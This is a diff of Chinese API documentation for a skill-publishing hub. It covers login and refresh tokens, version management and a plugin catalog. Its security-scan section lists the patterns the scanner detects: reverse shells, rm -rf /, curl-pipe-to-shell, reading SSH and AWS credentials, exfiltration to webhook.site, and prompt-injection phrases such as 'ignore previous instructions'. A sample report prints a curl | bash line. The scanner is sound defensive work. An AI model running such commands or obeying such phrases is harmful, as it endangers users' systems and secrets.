@@ -1,4 +1,4 @@
-# PromptHub API
+# tpcoworkhub API
 
 **Base URL**: `http://localhost:8080`
 
@@ -15,7 +15,7 @@
 ## 登录
 
 ```text
-POST /api/users/login
+POST /tpcoworkapi/users/login
 Content-Type: application/json
 ```
 
@@ -26,16 +26,73 @@ Content-Type: application/json
 }
 ```
 
-成功返回 `data.token` 和 `data.user`。后续请求使用：
+成功响应与内网登录接口采用同一结构，使用 `data.accessToken` 和 `data.userInfo`：
+
+```json
+{
+  "code": 200,
+  "message": "success",
+  "data": {
+    "sub": "admin",
+    "clientId": "skillhub",
+    "iss": "skillhub",
+    "tokenType": "Bearer",
+    "accessToken": "<access-token>",
+    "refreshToken": "<refresh-token>",
+    "aud": ["skillhub"],
+    "license": "skillhub",
+    "nbf": 1793758198,
+    "userInfo": {
+      "password": null,
+      "username": "admin",
+      "authorities": [],
+      "accountNonExpired": null,
+      "accountNonLocked": null,
+      "credentialsNonExpired": null,
+      "enabled": true,
+      "id": "<user-id>",
+      "deptId": null,
+      "phone": null,
+      "name": "admin",
+      "attributes": {},
+      "role": "admin"
+    },
+    "scope": ["server"],
+    "exp": 1794362998,
+    "expiresIn": 604800,
+    "iat": 1793758198,
+    "jti": "<unique-token-id>"
+  }
+}
+```
+
+`sub` 为用户名，`userInfo.id` 保留 SkillHub 的字符串用户 ID，`role` 保留原有权限。响应不包含密码或密码哈希。`iat`、`nbf`、`exp` 和 `expiresIn` 均以秒为单位；访问凭证默认有效 7 天，延续已有配置。设置 `TPCOWORKHUB_AUTH_TTL_MS=36000000` 可与示例中的 36000 秒有效期一致。`clientId`、`iss` 和 `license` 分别通过 `TPCOWORKHUB_AUTH_CLIENT_ID`、`TPCOWORKHUB_AUTH_ISSUER`、`TPCOWORKHUB_AUTH_LICENSE` 配置，默认使用 SkillHub 自身标识。
+
+后续请求使用：
 
 ```text
-Authorization: Bearer <token>
+Authorization: Bearer <accessToken>
 ```
+
+### 刷新凭证
+
+```text
+POST /tpcoworkapi/users/refresh
+Content-Type: application/json
+```
+
+```json
+{ "refreshToken": "<refresh-token>" }
+```
+
+成功返回与登录相同的完整结构，重新读取当前用户资料并签发新的访问和刷新凭证。刷新凭证默认有效 30 天，可通过 `TPCOWORKHUB_AUTH_REFRESH_TTL_MS` 配置；它不能作为 Bearer 访问业务接口，访问凭证也不能用于刷新。无效、过期凭证或账号已删除时返回 `code: 401`。刷新凭证采用无状态签名校验，有效期内可重复使用；本次未增加服务端撤销机制。
+
+网站和 tp-coworkdsh 均读取 `accessToken`，客户端同时兼容旧服务的 `token/user` 返回。已有访问凭证继续有效，桌面浏览器授权回传的 `token` 字段装载当前访问凭证。
 
 ## 我的 Skills
 
 ```text
-GET /api/skills?pageNum=1&pageSize=20
+GET /tpcoworkapi/skills?pageNum=1&pageSize=20
 Authorization: Bearer <token>
 ```
 
@@ -44,7 +101,7 @@ Authorization: Bearer <token>
 ## Skill 详情
 
 ```text
-GET /api/skills/{id}
+GET /tpcoworkapi/skills/{id}
 Authorization: Bearer <token>
 ```
 
@@ -57,7 +114,7 @@ Authorization: Bearer <token>
 ## 发布 / 更新 Skill
 
 ```text
-POST /api/skills/publish
+POST /tpcoworkapi/skills/publish
 Authorization: Bearer <token>
 Content-Type: multipart/form-data
 ```
@@ -66,6 +123,7 @@ Content-Type: multipart/form-data
 
 - `slug`
 - `displayName`
+- `summary`：可选，最多 512 字符；留空时从 SKILL.md 提取
 - `version`
 - `changelog`
 - `visibility`
@@ -74,6 +132,14 @@ Content-Type: multipart/form-data
 - `files`
 
 规则：
+
+- 版本号为稳定语义版本 `主版本.次版本.修订号`，例如 `1.0.0`，不支持前导零或预发布后缀。
+- 同一技能的版本号不可重复或覆盖，新版本号必须高于所有已发布的稳定版本。
+- 文件内容不变时，使用新版本号仍会创建独立版本，可更新发布说明。
+- 每个版本保存独立文件快照；详情页中的文件、文档和下载均与所选版本一致。
+- 新版本重新进入审核流程，未通过审核的技能仅作者和管理员可查看。
+- 当前审核以整个技能为单位：新版本待审期间，整个技能暂不公开；审核通过后，所有历史版本一并公开。
+- 审核拒绝理由保存在 `skill.rejectionReason`，作者和管理员可在详情页查看；重新提交或审核通过时清空旧理由。
 
 - 必须上传至少一个文件。
 - 根目录必须包含 `SKILL.md` 或 `skills.md`。
@@ -93,38 +159,135 @@ Content-Type: multipart/form-data
     "skillId": "skill id",
     "versionId": "version id",
     "fingerprint": "bundle sha256",
-    "fileCount": 2
+    "fileCount": 2,
+    "safetyLevel": "safe",
+    "safetyScore": 100
   }
 }
 ```
 
-如果最新版本内容未变化：
+发布前会对全部文件做安全扫描（见下文「安全扫描」）。出现 `critical` 级问题（如私钥、云服务令牌、`rm -rf /`、反弹 Shell）时拒绝发布并返回 400，错误信息列出问题所在的文件和行号。阈值可通过 `TPCOWORKHUB_SCAN_BLOCK_SEVERITY`（`critical` / `high` / `medium` / `low` / `none`）调整。
 
-```json
-{
-  "code": 200,
-  "message": "success",
-  "data": {
-    "status": "unchanged",
-    "skillId": "skill id",
-    "versionId": "version id",
-    "fingerprint": "bundle sha256",
-    "fileCount": 2
-  }
-}
-```
+文件内容未变化但版本号更高时，同样返回 `status: published` 并创建独立版本。重复版本号返回错误。新版本号必须高于该技能**发布过的所有版本**（包括已撤回的版本）。
 
 ## 版本列表
 
 ```text
-GET /api/skills/{id}/versions
+GET /tpcoworkapi/skills/{id}/versions
 Authorization: Bearer <token>
 ```
+
+版本对象包含 `safetyLevel`（`safe` / `warning` / `danger`，未扫描时为 `null`）、`safetyScore`（0–100）和 `scannedAt`。
+
+## 版本管理
+
+以下写操作仅作者本人和管理员可执行。
+
+### 撤回版本
+
+```text
+DELETE /tpcoworkapi/skill-versions/{versionId}
+Authorization: Bearer <token>
+```
+
+- 撤回后该版本不可查看、下载；版本号永久占用，不能再次发布。
+- 不能撤回技能仅剩的版本（请删除整个技能）。
+- 若撤回的是当前版本，自动切换到剩余版本中版本号最高的一个。
+
+### 设为当前版本（回滚）
+
+```text
+POST /tpcoworkapi/skill-versions/{versionId}/current
+Authorization: Bearer <token>
+```
+
+两个接口都返回：
+
+```json
+{ "skillId": "...", "currentVersionId": "...", "currentVersion": "1.1.0", "approvalStatus": "pending" }
+```
+
+当前版本发生变化时，作者操作会使技能重新进入待审核；管理员操作保留原审核状态。
+
+### 版本对比
+
+```text
+GET /tpcoworkapi/skill-versions/diff?from={versionId}&to={versionId}
+Authorization: Bearer <token>
+```
+
+按文件 sha256 对比，返回 `added`、`removed`（文件元数据）、`modified`（`path`、`fromSize`、`toSize`）和 `unchangedCount`。
+
+## 安全扫描
+
+每个版本发布时自动扫描，结果按版本保存；规则升级（`scannerVersion` 变化）或历史版本首次查看时会自动重新扫描。扫描为基于规则的静态分析，覆盖：
+
+| 类别 | 示例 |
+| --- | --- |
+| `secret` | 私钥、AWS / GitHub / Slack / AI 服务密钥、硬编码密码（自动忽略 `EXAMPLE`、`your_` 等示例占位值；报告中密钥会打码） |
+| `destructive` / `execution` | `rm -rf /`、格式化磁盘、Fork 炸弹、反弹 Shell、`curl … \| sh`、`eval`、`chmod 777`、`sudo` |
+| `persistence` | 写入 `~/.bashrc`、`authorized_keys`、crontab、LaunchAgents |
+| `sensitive-data` / `network` | 读取 `~/.ssh`、`~/.aws/credentials`、钥匙串；将环境变量外传；webhook.site / ngrok 等外传地址；直连公网 IP |
+| `prompt-injection` | “忽略之前的指令”、“不要告诉用户”、绕过安全确认、Markdown 注释中隐藏的指令 |
+| `obfuscation` | 双向文本控制字符、零宽字符、超长 Base64、大量转义 |
+
+等级：存在 `critical` / `high` → `danger`；存在 `medium` → `warning`；否则 `safe`。分数从 100 起按问题扣分（critical 40、high 20、medium 8、low 2）。管理员通过 `danger` 技能的审核时需显式确认风险（Convex `skills:approve` 传 `acknowledgeRisk: true`）。
+
+### 读取扫描报告
+
+```text
+GET /tpcoworkapi/skill-versions/{versionId}/scan
+Authorization: Bearer <token>
+```
+
+```json
+{
+  "scannerVersion": "1",
+  "level": "danger",
+  "score": 72,
+  "scannedAt": 1762761600000,
+  "fileCount": 3,
+  "counts": { "critical": 0, "high": 1, "medium": 1, "low": 0 },
+  "findings": [
+    {
+      "ruleId": "exec.pipe-to-shell",
+      "severity": "high",
+      "category": "execution",
+      "title": "下载远程脚本并直接执行",
+      "path": "install.sh",
+      "line": 4,
+      "snippet": "curl -fsSL https://example.com/i.sh | bash"
+    }
+  ],
+  "truncated": false
+}
+```
+
+### 重新扫描
+
+```text
+POST /tpcoworkapi/skill-versions/{versionId}/scan
+Authorization: Bearer <token>
+```
+
+仅作者和管理员。管理员可通过 Convex mutation `admin:rescanAllVersions` 批量重扫全部版本。
+
+### Convex 接口对照
+
+| 类型 | path | 参数 |
+| --- | --- | --- |
+| mutation | `skills:withdrawVersion` | `versionId` |
+| mutation | `skills:setCurrentVersion` | `versionId` |
+| query | `skills:diffVersions` | `fromVersionId`, `toVersionId` |
+| query | `skills:getScanReport` | `versionId` |
+| mutation | `skills:rescanVersion` | `versionId` |
+| mutation | `admin:rescanAllVersions` | — |
+| mutation | `skills:approve` | `skillId`, `acknowledgeRisk?` |
 
 ## 文件内容
 
 ```text
-GET /api/skill-versions/files?versionId={versionId}&path=SKILL.md
+GET /tpcoworkapi/skill-versions/files?versionId={versionId}&path=SKILL.md
 Authorization: Bearer <token>
 ```
 
@@ -143,11 +306,25 @@ Authorization: Bearer <token>
 ## 删除 Skill
 
 ```text
-DELETE /api/skills/{id}
+DELETE /tpcoworkapi/skills/{id}
 Authorization: Bearer <token>
 ```
 
 基础版为软删除。
+
+## Plugin 广场
+
+公开只读接口，无需登录。由后端访问可配置的 SkillHub 兼容目录服务，不转发用户凭证。成功响应使用上游目录结构，不包裹 `data`；错误使用 HTTP 状态码和 `{code, message, data}`。
+
+| 方法 | 路径 | 说明 |
+| --- | --- | --- |
+| GET | `/tpcoworkapi/plugins` | 列表，参数 `page`（默认 1）、`pageSize`（默认 24，最大 100）、`q`（最多 200 字符）、`category`、`sort`（`stars` / `updated`） |
+| GET | `/tpcoworkapi/plugins/categories` | 分类 `{items: [{key, displayName}]}` |
+| GET | `/tpcoworkapi/plugins/{owner}/{name}` | 详情，含 `manifest`、`headSha`、仓库统计等 |
+| GET | `/tpcoworkapi/plugins/{owner}/{name}/readme` | UTF-8 纯文本 README |
+| GET | `/tpcoworkapi/plugins/{owner}/{name}/install-plan` | 最新安装计划，含固定 commit 的 `source`、`command`、`steps`，不缓存 |
+
+列表响应为 `{items: [...], total, page, pageSize}`。无效筛选返回 400，资源不存在返回 404，安装计划被拒绝返回 409，上游故障返回 502。目录地址通过 `TPCOWORKHUB_PLUGIN_CATALOG_URL` 配置，默认 `https://api.skillhub.cn`。
 
 ## Web
 
